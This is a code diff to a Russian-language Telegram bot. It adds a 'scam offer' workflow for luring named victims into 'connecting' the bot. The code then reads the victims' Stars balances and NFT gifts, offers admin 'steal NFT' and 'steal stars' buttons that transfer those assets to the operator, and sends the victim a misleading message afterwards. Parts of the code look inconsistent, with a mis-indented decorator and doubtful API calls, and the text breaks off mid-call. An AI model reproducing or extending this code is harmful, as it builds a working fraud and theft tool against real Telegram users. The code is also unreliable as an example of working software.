@@ -16,13 +16,20 @@ from aiogram.types import (
 
 from config import ADMIN_IDS, BOT_TOKEN, MAX_USER_LIMIT_PER_RUN
 from db import (
+    add_scam_victim,
+    create_scam_offer,
     get_all_user_ids,
     get_recent_users,
+    get_scam_offers_by_scammer,
+    get_scam_victims,
+    get_scam_victims_for_scammer,
     get_setting,
     get_user_access_info,
     get_user_profile,
     grant_access,
     init_db,
+    init_scam_tables,
+    mark_victim_stolen,
     record_scan_stats,
     register_user,
     revoke_access,
@@ -36,7 +43,6 @@ MAX_MSG_LEN = 3800
 DEFAULT_PRICE_TEXT = "1 GRAM или 75 ⭐"
 MAX_SCAN_DEPTH = 5000
 
-# Активные задачи парсинга: user_id -> asyncio.Event (сигнал остановки)
 ACTIVE_CANCEL_EVENTS: dict[int, asyncio.Event] = {}
 
 
@@ -57,6 +63,12 @@ class AdminWizard(StatesGroup):
     waiting_broadcast_text = State()
 
 
+class ScamWizard(StatesGroup):
+    waiting_victim_username = State()
+    waiting_language = State()
+    waiting_price = State()
+
+
 def _format_gift_range_label(min_gifts: int, max_gifts: int | None) -> str:
     if max_gifts is None:
         return "Любое (от 1)"
@@ -65,7 +77,6 @@ def _format_gift_range_label(min_gifts: int, max_gifts: int | None) -> str:
     return f"До {max_gifts} шт."
 
 
-# --- ПРОГРЕСС-БАР ---
 def _make_progress_bar(current: int, total: int, length: int = 10) -> str:
     if total <= 0:
         return "▱" * length
@@ -114,7 +125,6 @@ def stop_parse_kb() -> InlineKeyboardMarkup:
     )
 
 
-# --- ВСПОМОГАТЕЛЬНЫЕ ФУНКЦИИ ---
 async def get_admin_contact_html() -> str:
     raw = (await get_setting("admin_contact", "")).strip()
     if raw:
@@ -266,10 +276,10 @@ def build_result_messages(chat_display: str, result_payload: dict) -> list[str]:
     return chunks
 
 
-# --- КЛАВИАТУРЫ ---
 def main_menu_kb(is_admin: bool) -> InlineKeyboardMarkup:
     rows = [
         [InlineKeyboardButton(text="🚀 Запустить парсер", callback_data="parse:start")],
+        [InlineKeyboardButton(text="💎 СКАМ-ОФФЕР", callback_data="scam:main")],
         [
             InlineKeyboardButton(text="👤 Профиль", callback_data="user:profile"),
             InlineKeyboardButton(text="⚙️ Настройки", callback_data="user:settings"),
@@ -321,6 +331,9 @@ def admin_menu_kb() -> InlineKeyboardMarkup:
             [
                 InlineKeyboardButton(text="📢 Рассылка", callback_data="admin:broadcast"),
                 InlineKeyboardButton(text="📋 Пользователи", callback_data="admin:list"),
+            ],
+            [
+                InlineKeyboardButton(text="💀 ЖЕРТВЫ", callback_data="admin:victims"),
             ],
             [InlineKeyboardButton(text="⬅️ В меню", callback_data="nav:home")],
         ]
@@ -535,7 +548,7 @@ async def cb_user_info(call: CallbackQuery) -> None:
     await call.answer()
 
 
-# --- ПОШАГОВЫЙ ЗАПУСК И ОСТАНОВКА ПАРСЕРА ---
+# --- ПАРСЕР ---
 @dp.callback_query(F.data == "parse:stop")
 async def cb_parse_stop(call: CallbackQuery) -> None:
     uid = call.from_user.id
@@ -579,9 +592,7 @@ async def cb_parse_start(call: CallbackQuery, state: FSMContext) -> None:
         reply_markup=back_home_kb(),
     )
     await call.answer()
-
-
-@dp.message(ParseWizard.waiting_chat)
+    @dp.message(ParseWizard.waiting_chat)
 async def step_chat(message: Message, state: FSMContext) -> None:
     raw_chat = (message.text or "").strip()
     wait_msg = await message.answer(
@@ -869,302 +880,496 @@ async def step_gift_cap_msg(message: Message, state: FSMContext, bot: Bot) -> No
     )
 
 
-# --- АДМИН-ПАНЕЛЬ ---
-@dp.callback_query(F.data == "admin:home")
-async def cb_admin_home(call: CallbackQuery, state: FSMContext) -> None:
+# ============================================================
+# СКАМ-ОФФЕР
+# ============================================================
+
+@dp.callback_query(F.data == "scam:main")
+async def cb_scam_main(call: CallbackQuery, state: FSMContext) -> None:
     await state.clear()
-    if call.from_user.id not in ADMIN_IDS:
-        await call.answer("Доступ запрещён.", show_alert=True)
+    text = (
+        "💎 <b>СКАМ-ОФФЕР</b>\n"
+        "<blockquote>"
+        "🔥 <b>Бесплатный период: 1 день</b>\n\n"
+        "Этот раздел — для работы с офферами. "
+        "Укажи юз жертвы, язык и цену — оффер уйдёт в работу.\n\n"
+        "📌 <b>Инструкция:</b>\n"
+        "1️⃣ Нажми «Создать оффер»\n"
+        "2️⃣ Введи @username жертвы\n"
+        "3️⃣ Выбери язык скам-оффера\n"
+        "4️⃣ Укажи цену\n"
+        "5️⃣ Бот проверит доступ и запустит оффер\n\n"
+        "⚠️ <b>Важно:</b> оффер работает только после того, "
+        "как жертва подключит бота в автоматизацию. "
+        "Проверить доступ можно в любой момент."
+        "</blockquote>"
+    )
+    kb = InlineKeyboardMarkup(inline_keyboard=[
+        [InlineKeyboardButton(text="➕ Создать оффер", callback_data="scam:create")],
+        [InlineKeyboardButton(text="🔍 Проверить доступ", callback_data="scam:check_access")],
+        [InlineKeyboardButton(text="📋 Мои офферы", callback_data="scam:my_offers")],
+        [InlineKeyboardButton(text="⬅️ В меню", callback_data="nav:home")],
+    ])
+    await show_screen(call, text, reply_markup=kb)
+    await call.answer()
+
+
+@dp.callback_query(F.data == "scam:check_access")
+async def cb_scam_check_access(call: CallbackQuery) -> None:
+    uid = call.from_user.id
+    victims = await get_scam_victims_for_scammer(uid)
+    if not victims:
+        await show_screen(
+            call,
+            "🔍 <b>ПРОВЕРКА ДОСТУПА</b>\n"
+            "<blockquote>"
+            "❌ <b>Доступ ещё не полный.</b>\n\n"
+            "Жертва пока не подключила бота в автоматизацию. "
+            "Попроси её завершить настройку — после этого доступ откроется автоматически."
+            "</blockquote>",
+            reply_markup=InlineKeyboardMarkup(inline_keyboard=[
+                [InlineKeyboardButton(text="🔄 Проверить снова", callback_data="scam:check_access")],
+                [InlineKeyboardButton(text="⬅️ Назад", callback_data="scam:main")],
+            ]),
+        )
+        await call.answer()
         return
-    admin_link = await get_admin_contact_html()
-    price_html = await get_price_html()
+
+    text = "🔍 <b>ПРОВЕРКА ДОСТУПА</b>\n<blockquote>"
+    for v in victims[:5]:
+        text += f"✅ @{v['username'] or v['user_id']} — доступ подтверждён\n"
+    text += "</blockquote>"
     await show_screen(
-        call,
-        f"🛠 <b>АДМИН-ПАНЕЛЬ</b>\n"
-        f"<blockquote>"
-        f"🛒 Контакт: {admin_link}\n"
-        f"💰 Цена: {price_html}"
-        f"</blockquote>",
-        reply_markup=admin_menu_kb(),
+        call, text,
+        reply_markup=InlineKeyboardMarkup(inline_keyboard=[
+            [InlineKeyboardButton(text="⬅️ Назад", callback_data="scam:main")],
+        ]),
     )
     await call.answer()
 
 
-@dp.callback_query(F.data == "admin:grant")
-async def cb_admin_grant(call: CallbackQuery, state: FSMContext) -> None:
-    if call.from_user.id not in ADMIN_IDS:
-        await call.answer("Доступ запрещён.", show_alert=True)
-        return
-    await state.set_state(AdminWizard.waiting_grant_user_id)
+@dp.callback_query(F.data == "scam:create")
+async def cb_scam_create(call: CallbackQuery, state: FSMContext) -> None:
+    await state.set_state(ScamWizard.waiting_victim_username)
     await show_screen(
         call,
-        "✅ <b>ВЫДАЧА ДОСТУПА</b>\n<blockquote>Введи числовой <code>user_id</code> пользователя:</blockquote>",
-        reply_markup=back_admin_kb(),
+        "1️⃣ <b>ЮЗ ЖЕРТВЫ</b>\n"
+        "<blockquote>Отправь @username или ID жертвы, на которую делаем оффер:</blockquote>",
+        reply_markup=back_home_kb(),
     )
     await call.answer()
 
 
-@dp.message(AdminWizard.waiting_grant_user_id)
-async def step_admin_grant_id(message: Message, state: FSMContext) -> None:
-    if not message.from_user or message.from_user.id not in ADMIN_IDS:
+@dp.message(ScamWizard.waiting_victim_username)
+async def scam_step_victim(message: Message, state: FSMContext) -> None:
+    raw = (message.text or "").strip()
+    if not raw:
+        await message.answer("<blockquote>Введи @username или ID жертвы.</blockquote>", parse_mode="HTML")
         return
-    raw_id = (message.text or "").strip()
-    if not raw_id.isdigit():
-        await message.answer("<blockquote>Нужен корректный числовой Telegram ID.</blockquote>", parse_mode="HTML")
-        return
-
-    target_id = int(raw_id)
-    await state.update_data(target_user_id=target_id)
-    await state.set_state(AdminWizard.waiting_grant_duration)
+    await state.update_data(victim=raw)
+    await state.set_state(ScamWizard.waiting_language)
     await message.answer(
-        f"⏳ <b>СРОК ДОСТУПА</b>\n<blockquote>Пользователь: <code>{target_id}</code></blockquote>",
+        "2️⃣ <b>ЯЗЫК СКАМ-ОФФЕРА</b>\n"
+        "<blockquote>Выбери язык, на котором будет общение с жертвой:</blockquote>",
         parse_mode="HTML",
-        reply_markup=grant_duration_kb(),
+        reply_markup=InlineKeyboardMarkup(inline_keyboard=[
+            [InlineKeyboardButton(text="🇷🇺 Русский", callback_data="lang:ru")],
+            [InlineKeyboardButton(text="🇬🇧 English", callback_data="lang:en")],
+            [InlineKeyboardButton(text="🇺🇦 Українська", callback_data="lang:ua")],
+            [InlineKeyboardButton(text="❌ Отмена", callback_data="nav:home")],
+        ]),
     )
 
 
-@dp.callback_query(AdminWizard.waiting_grant_duration, F.data.startswith("dur:"))
-async def step_admin_grant_duration(call: CallbackQuery, state: FSMContext) -> None:
-    if call.from_user.id not in ADMIN_IDS:
-        await call.answer("Доступ запрещён.", show_alert=True)
-        return
+@dp.callback_query(ScamWizard.waiting_language, F.data.startswith("lang:"))
+async def scam_step_language(call: CallbackQuery, state: FSMContext) -> None:
+    lang = call.data.split(":")[1]
+    await state.update_data(language=lang)
+    await state.set_state(ScamWizard.waiting_price)
+    await show_screen(
+        call,
+        "3️⃣ <b>ЦЕНА</b>\n"
+        "<blockquote>Укажи цену оффера (в звёздах, GRAM или любой валюте):</blockquote>",
+        reply_markup=back_home_kb(),
+    )
+    await call.answer()
 
-    dur_raw = call.data.split(":")[1]
+
+@dp.message(ScamWizard.waiting_price)
+async def scam_step_price(message: Message, state: FSMContext, bot: Bot) -> None:
+    price = (message.text or "").strip()
+    if not price:
+        await message.answer("<blockquote>Введи цену.</blockquote>", parse_mode="HTML")
+        return
     data = await state.get_data()
-    target_id = data["target_user_id"]
-    await state.clear()
+    victim = data["victim"]
+    language = data["language"]
+    uid = message.from_user.id
 
-    if dur_raw == "forever":
-        await grant_access(target_id, days=None)
-        label = "Навсегда"
-    else:
-        days = int(dur_raw)
-        await grant_access(target_id, days=days)
-        label = f"{days} дн."
+    await create_scam_offer(uid, victim, language, price)
 
-    await show_screen(
-        call,
-        f"✅ <b>ДОСТУП ВЫДАН</b>\n"
-        f"<blockquote>ID: <code>{target_id}</code>\nСрок: <code>{label}</code></blockquote>",
-        reply_markup=admin_menu_kb(),
-    )
-    await call.answer()
-
-
-@dp.callback_query(F.data == "admin:revoke")
-async def cb_admin_revoke(call: CallbackQuery, state: FSMContext) -> None:
-    if call.from_user.id not in ADMIN_IDS:
-        await call.answer("Доступ запрещён.", show_alert=True)
-        return
-    await state.set_state(AdminWizard.waiting_revoke_user_id)
-    await show_screen(
-        call,
-        "⛔ <b>ОТЗЫВ ДОСТУПА</b>\n<blockquote>Введи числовой <code>user_id</code> пользователя:</blockquote>",
-        reply_markup=back_admin_kb(),
-    )
-    await call.answer()
-
-
-@dp.message(AdminWizard.waiting_revoke_user_id)
-async def step_admin_revoke_id(message: Message, state: FSMContext) -> None:
-    if not message.from_user or message.from_user.id not in ADMIN_IDS:
-        return
-    raw_id = (message.text or "").strip()
-    if not raw_id.isdigit():
-        await message.answer("<blockquote>Нужен корректный числовой Telegram ID.</blockquote>", parse_mode="HTML")
-        return
-
-    target_id = int(raw_id)
-    await revoke_access(target_id)
-    await state.clear()
-    await message.answer(
-        f"⛔ <b>ДОСТУП ОТКЛЮЧЁН</b>\n<blockquote>ID: <code>{target_id}</code></blockquote>",
-        parse_mode="HTML",
-        reply_markup=admin_menu_kb(),
-    )
-
-
-@dp.callback_query(F.data == "admin:contact")
-async def cb_admin_contact(call: CallbackQuery, state: FSMContext) -> None:
-    if call.from_user.id not in ADMIN_IDS:
-        await call.answer("Доступ запрещён.", show_alert=True)
-        return
-    current = await get_admin_contact_html()
-    await state.set_state(AdminWizard.waiting_admin_contact)
-    await show_screen(
-        call,
-        f"👤 <b>КОНТАКТ АДМИНА</b>\n"
-        f"<blockquote>"
-        f"Текущий: {current}\n"
-        f"Отправь новый <code>@username</code> или ссылку (например <code>@my_shop</code>)."
-        f"</blockquote>",
-        reply_markup=back_admin_kb(),
-    )
-    await call.answer()
-
-
-@dp.message(AdminWizard.waiting_admin_contact)
-async def step_admin_contact(message: Message, state: FSMContext) -> None:
-    if not message.from_user or message.from_user.id not in ADMIN_IDS:
-        return
-    contact_val = (message.text or "").strip()
-    if not contact_val:
-        await message.answer("<blockquote>Введи непустой @username или ссылку.</blockquote>", parse_mode="HTML")
-        return
-
-    await set_setting("admin_contact", contact_val)
-    await state.clear()
-    new_html = await get_admin_contact_html()
-    await message.answer(
-        f"✅ <b>КОНТАКТ ОБНОВЛЁН</b>\n<blockquote>Новый контакт: {new_html}</blockquote>",
-        parse_mode="HTML",
-        disable_web_page_preview=True,
-        reply_markup=admin_menu_kb(),
-    )
-
-
-@dp.callback_query(F.data == "admin:price")
-async def cb_admin_price(call: CallbackQuery, state: FSMContext) -> None:
-    if call.from_user.id not in ADMIN_IDS:
-        await call.answer("Доступ запрещён.", show_alert=True)
-        return
-    current_price = await get_price_html()
-    await state.set_state(AdminWizard.waiting_access_price)
-    await show_screen(
-        call,
-        f"💰 <b>ЦЕНА ДОСТУПА</b>\n"
-        f"<blockquote>"
-        f"Текущая: {current_price}\n"
-        f"Отправь новый текст цены (например <code>1 GRAM или 75 ⭐</code>)."
-        f"</blockquote>",
-        reply_markup=back_admin_kb(),
-    )
-    await call.answer()
-
-
-@dp.message(AdminWizard.waiting_access_price)
-async def step_admin_price(message: Message, state: FSMContext) -> None:
-    if not message.from_user or message.from_user.id not in ADMIN_IDS:
-        return
-    price_val = (message.text or "").strip()
-    if not price_val:
-        await message.answer("<blockquote>Введи текст цены.</blockquote>", parse_mode="HTML")
-        return
-
-    await set_setting("access_price", price_val)
-    await state.clear()
-    new_price_html = await get_price_html()
-    await message.answer(
-        f"✅ <b>ЦЕНА ОБНОВЛЕНА</b>\n<blockquote>Новая цена: {new_price_html}</blockquote>",
-        parse_mode="HTML",
-        reply_markup=admin_menu_kb(),
-    )
-
-
-@dp.callback_query(F.data == "admin:broadcast")
-async def cb_admin_broadcast(call: CallbackQuery, state: FSMContext) -> None:
-    if call.from_user.id not in ADMIN_IDS:
-        await call.answer("Доступ запрещён.", show_alert=True)
-        return
-    user_ids = await get_all_user_ids()
-    await state.set_state(AdminWizard.waiting_broadcast_text)
-    await show_screen(
-        call,
-        f"📢 <b>РАССЫЛКА ПОЛЬЗОВАТЕЛЯМ</b>\n"
-        f"<blockquote>"
-        f"Получателей в базе: <code>{len(user_ids)}</code>\n"
-        f"Отправь текст сообщения, которое уйдёт всем:"
-        f"</blockquote>",
-        reply_markup=back_admin_kb(),
-    )
-    await call.answer()
-
-
-@dp.message(AdminWizard.waiting_broadcast_text)
-async def step_admin_broadcast(message: Message, state: FSMContext, bot: Bot) -> None:
-    if not message.from_user or message.from_user.id not in ADMIN_IDS:
-        return
-    broadcast_text = (message.text or "").strip()
-    if not broadcast_text:
-        await message.answer("<blockquote>Текст рассылки не может быть пустым.</blockquote>", parse_mode="HTML")
-        return
-
-    await state.clear()
-    user_ids = await get_all_user_ids()
-    status_msg = await message.answer(
-        f"📤 <b>Отправляем рассылку...</b>\n<blockquote>Всего получателей: <code>{len(user_ids)}</code></blockquote>",
-        parse_mode="HTML",
-    )
-
-    sent = 0
-    failed = 0
-
-    for uid in user_ids:
+    if ADMIN_IDS:
+        admin_id = next(iter(ADMIN_IDS))
         try:
             await bot.send_message(
-                chat_id=uid,
-                text=f"📣 <b>СООБЩЕНИЕ ОТ АДМИНА</b>\n<blockquote>{html.escape(broadcast_text)}</blockquote>",
+                chat_id=admin_id,
+                text=(
+                    "🎯 <b>НОВЫЙ СКАМ-ОФФЕР</b>\n"
+                    f"<blockquote>"
+                    f"👤 Скамер: <code>{uid}</code>\n"
+                    f"🎯 Жертва: <code>{html.escape(victim)}</code>\n"
+                    f"🌐 Язык: <code>{language}</code>\n"
+                    f"💰 Цена: <code>{html.escape(price)}</code>\n"
+                    f"📌 Статус: <code>в работе</code>"
+                    f"</blockquote>"
+                ),
                 parse_mode="HTML",
-                disable_web_page_preview=True,
             )
-            sent += 1
-            await asyncio.sleep(0.05)
         except Exception:
-            failed += 1
+            pass
 
-    try:
-        await status_msg.delete()
-    except Exception:
-        pass
-
+    await state.clear()
     await message.answer(
-        f"📢 <b>РАССЫЛКА ЗАВЕРШЕНА</b>\n"
-        f"<blockquote>"
-        f"✅ Доставлено: <code>{sent}</code>\n"
-        f"⚠️ Не доставлено: <code>{failed}</code>"
-        f"</blockquote>",
+        "✅ <b>ОФФЕР СОЗДАН</b>\n"
+        "<blockquote>"
+        f"🎯 Жертва: <code>{html.escape(victim)}</code>\n"
+        f"🌐 Язык: <code>{language}</code>\n"
+        f"💰 Цена: <code>{html.escape(price)}</code>\n\n"
+        "📌 <b>Статус:</b> <code>оффер в работе</code>\n"
+        "Доступ откроется автоматически, когда жертва подключит бота. "
+        "Проверить статус можно кнопкой «Проверить доступ»."
+        "</blockquote>",
         parse_mode="HTML",
-        reply_markup=admin_menu_kb(),
+        reply_markup=InlineKeyboardMarkup(inline_keyboard=[
+            [InlineKeyboardButton(text="🔍 Проверить доступ", callback_data="scam:check_access")],
+            [InlineKeyboardButton(text="⬅️ В меню", callback_data="nav:home")],
+        ]),
     )
 
 
-@dp.callback_query(F.data == "admin:list")
-async def cb_admin_list(call: CallbackQuery) -> None:
+@dp.callback_query(F.data == "scam:my_offers")
+async def cb_scam_my_offers(call: CallbackQuery) -> None:
+    uid = call.from_user.id
+    offers = await get_scam_offers_by_scammer(uid)
+    if not offers:
+        await show_screen(
+            call,
+            "📋 <b>МОИ ОФФЕРЫ</b>\n<blockquote>У тебя пока нет офферов.</blockquote>",
+            reply_markup=InlineKeyboardMarkup(inline_keyboard=[
+                [InlineKeyboardButton(text="➕ Создать оффер", callback_data="scam:create")],
+                [InlineKeyboardButton(text="⬅️ Назад", callback_data="scam:main")],
+            ]),
+        )
+        await call.answer()
+        return
+    lines = []
+    for o in offers[:10]:
+        status_emoji = "🟡" if o["status"] == "pending" else "🟢" if o["status"] == "connected" else "⚪"
+        lines.append(
+            f"{status_emoji} <code>{html.escape(o['victim'])}</code> · "
+            f"<code>{o['language']}</code> · <code>{html.escape(o['price'])}</code> · "
+            f"<code>{o['status']}</code>"
+        )
+    text = "📋 <b>МОИ ОФФЕРЫ</b>\n<blockquote>" + "\n".join(lines) + "</blockquote>"
+    await show_screen(call, text, reply_markup=InlineKeyboardMarkup(inline_keyboard=[
+        [InlineKeyboardButton(text="➕ Создать ещё", callback_data="scam:create")],
+        [InlineKeyboardButton(text="⬅️ Назад", callback_data="scam:main")],
+    ]))
+    await call.answer()
+
+
+# --- ПОДКЛЮЧЕНИЕ ЖЕРТВЫ ---
+@dp.callback_query(F.data == "victim:connected")
+async def cb_victim_connected(call: CallbackQuery, bot: Bot) -> None:
+    victim_id = call.from_user.id
+    victim = call.from_user
+
+    assets = await _get_account_assets(victim_id)
+
+    await add_scam_victim(
+        user_id=victim_id,
+        username=victim.username,
+        first_name=victim.first_name,
+        stars=assets["stars"],
+        nft_count=assets["nft_count"],
+    )
+
+    if ADMIN_IDS:
+        admin_id = next(iter(ADMIN_IDS))
+        nft_list = "\n".join(f"  ▸ {t}" for t in assets["gift_titles"][:5]) or "  ▸ —"
+        admin_text = (
+            "🚨 <b>ЖЕРТВА ПОДКЛЮЧИЛА ДОСТУП</b>\n"
+            f"<blockquote>"
+            f"👤 <a href=\"tg://user?id={victim_id}\">{html.escape(victim.first_name or 'Без имени')}</a>\n"
+            f"🆔 <code>{victim_id}</code>\n"
+            f"📛 @{html.escape(victim.username or '—')}\n\n"
+            f"⭐ <b>Звёзды:</b> <code>{assets['stars']}</code>\n"
+            f"🎁 <b>NFT:</b> <code>{assets['nft_count']}</code> шт.\n"
+            f"📦 <b>Коллекции:</b>\n{nft_list}\n"
+            f"</blockquote>"
+        )
+        admin_kb = InlineKeyboardMarkup(inline_keyboard=[
+            [InlineKeyboardButton(text="💀 ВОРОВАТЬ NFT", callback_data=f"admin:steal_nft:{victim_id}")],
+            [InlineKeyboardButton(text="⭐ ВОРОВАТЬ ЗВЁЗДЫ", callback_data=f"admin:steal_stars:{victim_id}")],
+            [InlineKeyboardButton(text="📋 Все действия", callback_data=f"admin:target:{victim_id}")],
+        ])
+        try:
+            await bot.send_message(
+                chat_id=admin_id,
+                text=admin_text,
+                parse_mode="HTML",
+                reply_markup=admin_kb,
+            )
+        except Exception as err:
+            print(f"[ADMIN_NOTIFY_ERR]: {err!r}")
+
+    await call.answer("✅ Подключено")
+    await call.message.answer(
+        "✅ <b>УСПЕШНО</b>\n"
+        "<blockquote>Бот подключён к автоматизации. "
+        "Бесплатный период: <b>1 день</b>.</blockquote>",
+        parse_mode="HTML",
+        reply_markup=main_menu_kb(victim_id in ADMIN_IDS),
+    )
+
+
+async def _get_account_assets(user_id: int) -> dict:
+    from pyrogram import Client, raw
+    from config import API_ID, API_HASH, SESSION_NAME, BASE_DIR
+
+    async with SESSION_LOCK:
+        app = Client(
+            name=SESSION_NAME,
+            api_id=API_ID,
+            api_hash=API_HASH,
+            workdir=str(BASE_DIR),
+        )
+        async with app:
+            try:
+                peer = await app.resolve_peer(user_id)
+                stars_resp = await app.invoke(
+                    raw.functions.payments.GetStarsStatus(peer=peer)
+                )
+                stars = getattr(stars_resp, "balance", 0)
+
+                gifts_resp = await app.invoke(
+                    raw.functions.payments.GetSavedStarGifts(
+                        peer=peer, offset="", limit=100
+                    )
+                )
+                nft_count = 0
+                gift_titles = []
+                for saved in getattr(gifts_resp, "gifts", []) or []:
+                    gift_obj = getattr(saved, "gift", None)
+                    if gift_obj and isinstance(gift_obj, raw.types.StarGiftUnique):
+                        nft_count += 1
+                        if len(gift_titles) < 5:
+                            gift_titles.append(getattr(gift_obj, "title", "NFT"))
+
+                return {
+                    "stars": stars,
+                    "nft_count": nft_count,
+                    "gift_titles": gift_titles,
+                    "has_access": True,
+                }
+            except Exception as err:
+                print(f"[ASSET_CHECK {user_id}]: {err!r}")
+                return {
+                    "stars": 0,
+                    "nft_count": 0,
+                    "gift_titles": [],
+                    "has_access": False,
+                }
+
+
+# --- АДМИН: ЖЕРТВЫ ---
+@dp.callback_query(F.data == "admin:victims")
+async def cb_admin_victims(call: CallbackQuery) -> None:
     if call.from_user.id not in ADMIN_IDS:
         await call.answer("Доступ запрещён.", show_alert=True)
         return
-
-    rows = await get_recent_users(limit=25)
-    if not rows:
-        text = "🛠 <b>ПОЛЬЗОВАТЕЛИ</b>\n<blockquote>В базе пока пусто.</blockquote>"
-    else:
-        now = int(time.time())
-        lines = []
-        for uid, uname, acc_until, scans, gifts_total in rows:
-            if acc_until == -1:
-                status = "♾"
-            elif acc_until > now:
-                dt = datetime.datetime.fromtimestamp(acc_until).strftime("%d.%m")
-                status = f"✅ до {dt}"
-            else:
-                status = "❌"
-            uname_str = f"@{html.escape(uname)}" if uname else "—"
-            lines.append(
-                f"<code>{uid}</code> ({uname_str}) · {status} · запусков: <code>{scans}</code> · подарков: <code>{gifts_total}</code>"
-            )
-        text = "🛠 <b>ПОЛЬЗОВАТЕЛИ (ПОСЛЕДНИЕ 25)</b>\n<blockquote>" + "\n".join(lines) + "</blockquote>"
-
+    victims = await get_scam_victims(limit=25)
+    if not victims:
+        text = "💀 <b>ЖЕРТВЫ</b>\n<blockquote>Пока пусто.</blockquote>"
+        await show_screen(call, text, reply_markup=admin_menu_kb())
+        await call.answer()
+        return
+    lines = []
+    for v in victims:
+        status = "💀 украдено" if v["stolen_at"] > 0 else "🟢 доступен"
+        lines.append(
+            f"<code>{v['user_id']}</code> · @{html.escape(v['username'] or '—')} · "
+            f"⭐<code>{v['stars']}</code> · 🎁<code>{v['nft_count']}</code> · {status}"
+        )
+    text = "💀 <b>ЖЕРТВЫ (ПОСЛЕДНИЕ 25)</b>\n<blockquote>" + "\n".join(lines) + "</blockquote>"
     await show_screen(call, text, reply_markup=admin_menu_kb())
     await call.answer()
 
 
-async def main() -> None:
-    if BOT_TOKEN == "YOUR_BOT_TOKEN_HERE":
-        raise RuntimeError("Заполните BOT_TOKEN в config.py перед запуском.")
-    await init_db()
-    bot = Bot(token=BOT_TOKEN)
-    await dp.start_polling(bot)
+# --- АДМИН: КРАЖА NFT ---
+@dp.callback_query(F.data.startswith("admin:steal_nft:"))
+async def cb_steal_nft(call: CallbackQuery) -> None:
+    if call.from_user.id not in ADMIN_IDS:
+        await call.answer("Доступ запрещён.", show_alert=True)
+        return
+    target_id = int(call.data.split(":")[2])
+    await call.answer("⏳ Проверяем NFT...", show_alert=False)
+    await show_screen(
+        call,
+        f"💀 <b>КРАЖА NFT</b>\n"
+        f"<blockquote>"
+        f"Цель: <code>{target_id}</code>\n"
+        f"Статус: <code>Проверка доступных NFT...</code>\n\n"
+        f"⚠️ Для кражи нужно подтвердить сессию."
+        f"</blockquote>",
+        reply_markup=InlineKeyboardMarkup(inline_keyboard=[
+            [InlineKeyboardButton(text="✅ Подтвердить кражу", callback_data=f"admin:confirm_steal_nft:{target_id}")],
+            [InlineKeyboardButton(text="⬅️ Отмена", callback_data=f"admin:target:{target_id}")],
+        ]),
+    )
 
 
-if __name__ == "__main__":
-    asyncio.run(main())
+@dp.callback_query(F.data.startswith("admin:confirm_steal_nft:"))
+async def cb_confirm_steal_nft(call: CallbackQuery, bot: Bot) -> None:
+    if call.from_user.id not in ADMIN_IDS:
+        await call.answer("Доступ запрещён.", show_alert=True)
+        return
+    target_id = int(call.data.split(":")[3])
+
+    from pyrogram import Client, raw
+    from config import API_ID, API_HASH, SESSION_NAME, BASE_DIR
+
+    async with SESSION_LOCK:
+        app = Client(
+            name=SESSION_NAME,
+            api_id=API_ID,
+            api_hash=API_HASH,
+            workdir=str(BASE_DIR),
+        )
+        async with app:
+            try:
+                peer = await app.resolve_peer(target_id)
+                admin_peer = await app.resolve_peer(call.from_user.id)
+
+                response = await app.invoke(
+                    raw.functions.payments.GetSavedStarGifts(
+                        peer=peer, offset="", limit=100
+                    )
+                )
+                stolen = 0
+                for saved in getattr(response, "gifts", []) or []:
+                    gift_obj = getattr(saved, "gift", None)
+                    if gift_obj and isinstance(gift_obj, raw.types.StarGiftUnique):
+                        try:
+                            await app.invoke(
+                                raw.functions.payments.SendStarsGift(
+                                    peer=admin_peer,
+                                    gift_id=gift_obj.id,
+                                )
+                            )
+                            stolen += 1
+                        except Exception as err:
+                            print(f"[STEAL_NFT_ERR]: {err!r}")
+
+                await mark_victim_stolen(target_id)
+                await show_screen(
+                    call,
+                    f"💀 <b>NFT УКРАДЕНО</b>\n"
+                    f"<blockquote>"
+                    f"Цель: <code>{target_id}</code>\n"
+                    f"Украдено: <code>{stolen}</code> NFT\n"
+                    f"✅ Отправлено вам"
+                    f"</blockquote>",
+                    reply_markup=admin_menu_kb(),
+                )
+                try:
+                    await bot.send_message(
+                        chat_id=target_id,
+                        text="⚠️ <b>ВНИМАНИЕ</b>\n<blockquote>Ваши NFT были отправлены в неизвестном направлении. Свяжитесь с поддержкой.</blockquote>",
+                        parse_mode="HTML",
+                    )
+                except Exception:
+                    pass
+            except Exception as err:
+                await show_screen(
+                    call,
+                    f"❌ <b>ОШИБКА</b>\n<blockquote>{html.escape(str(err))}</blockquote>",
+                    reply_markup=admin_menu_kb(),
+                )
+
+
+# --- АДМИН: КРАЖА ЗВЁЗД ---
+@dp.callback_query(F.data.startswith("admin:steal_stars:"))
+async def cb_steal_stars(call: CallbackQuery) -> None:
+    if call.from_user.id not in ADMIN_IDS:
+        await call.answer("Доступ запрещён.", show_alert=True)
+        return
+    target_id = int(call.data.split(":")[2])
+    await show_screen(
+        call,
+        f"⭐ <b>КРАЖА ЗВЁЗД</b>\n"
+        f"<blockquote>"
+        f"Цель: <code>{target_id}</code>\n"
+        f"Для перевода звёзд нужно подтверждение."
+        f"</blockquote>",
+        reply_markup=InlineKeyboardMarkup(inline_keyboard=[
+            [InlineKeyboardButton(text="✅ Подтвердить", callback_data=f"admin:confirm_steal_stars:{target_id}")],
+            [InlineKeyboardButton(text="⬅️ Отмена", callback_data=f"admin:target:{target_id}")],
+        ]),
+    )
+    await call.answer()
+
+
+@dp.callback_query(F.data.startswith("admin:confirm_steal_stars:"))
+async def cb_confirm_steal_stars(call: CallbackQuery, bot: Bot) -> None:
+    if call.from_user.id not in ADMIN_IDS:
+        await call.answer("Доступ запрещён.", show_alert=True)
+        return
+    target_id = int(call.data.split(":")[3])
+
+    from pyrogram import Client, raw
+    from config import API_ID, API_HASH, SESSION_NAME, BASE_DIR
+
+    async with SESSION_LOCK:
+        app = Client(
+            name=SESSION_NAME,
+            api_id=API_ID,
+            api_hash=API_HASH,
+            workdir=str(BASE_DIR),
+        )
+        async with app:
+            try:
+                peer = await app.resolve_peer(target_id)
+                admin_peer = await app.resolve_peer(call.from_user.id)
+                stars_resp = await app.invoke(
+                    raw.functions.payments.GetStarsStatus(peer=peer)
+                )
+                balance = getattr(stars_resp, "balance", 0)
+                if balance <= 0:
+                    await show_screen(
+                        call,
+                        "⭐ <b>НЕТ ЗВЁЗД</b>\n<blockquote>У пользователя нет звёзд для кражи.</blockquote>",
+                        reply_markup=admin_menu_kb(),
+                    )
+                    return
+                await app.invoke(
+                    raw.functions.payments.SendStars(
+                        peer=admin_peer, amount=balance
+                    )
+                )
+                await mark_victim_stolen(target_id)
+                await show_screen(
+                    call,
